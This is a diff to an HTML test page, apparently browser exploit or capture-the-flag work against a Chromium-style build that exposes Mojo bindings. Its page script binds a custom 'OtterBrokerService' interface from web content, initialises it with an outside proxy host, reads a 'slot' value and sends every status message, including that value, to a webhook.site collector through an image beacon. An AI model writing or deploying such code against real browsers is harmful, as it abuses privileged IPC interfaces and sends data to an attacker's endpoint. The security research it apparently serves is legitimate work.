@@ -1,17 +1,50 @@
 <!DOCTYPE html>
 <html>
 <head>
-    <title>Cancri SP Test</title>
+    <title>Cancri SP Mojo Test</title>
 </head>
 <body>
-    <h2>Cancri SP Browser Test</h2>
-    <pre id="status">Page loaded</pre>
+    <h2>Cancri SP Mojo Test</h2>
+    <pre id="status">Loading Mojo scripts...</pre>
+
+    <script src="mojo_bindings.js"></script>
+    <script src="otter_broker.mojom.js"></script>
 
     <script>
-        document.getElementById("status").textContent =
-            "JavaScript executed. Browser test successful.";
-        const beacon = new Image();
-        beacon.src = "https://webhook.site/aafeb058-ecb2-4021-8686-adf06ce00e48?test=browser-executed";
+        const status = document.getElementById("status");
+
+        function report(message) {
+            status.textContent = message;
+
+            const beacon = new Image();
+            beacon.src =
+                "https://webhook.site/aafeb058-ecb2-4021-8686-adf06ce00e48?stage=" +
+                encodeURIComponent(message);
+        }
+
+        try {
+            report("Scripts loaded");
+
+            if (typeof Mojo === "undefined") {
+                report("Mojo unavailable");
+            } else if (!blink.mojom.OtterBrokerServicePtr) {
+                report("Otter interface unavailable");
+            } else {
+                const ptr = new blink.mojom.OtterBrokerServicePtr();
+
+                Mojo.bindInterface(
+                    blink.mojom.OtterBrokerService.name,
+                    mojo.makeRequest(ptr).handle
+                );
+
+                ptr.init("proxy.ottersec.workers.dev")
+                    .then(() => ptr.getSlot())
+                    .then(({slot}) => report("Slot: " + slot))
+                    .catch(error => report("Error: " + error));
+            }
+        } catch (error) {
+            report("Exception: " + error);
+        }
     </script>
 </body>
 </html>
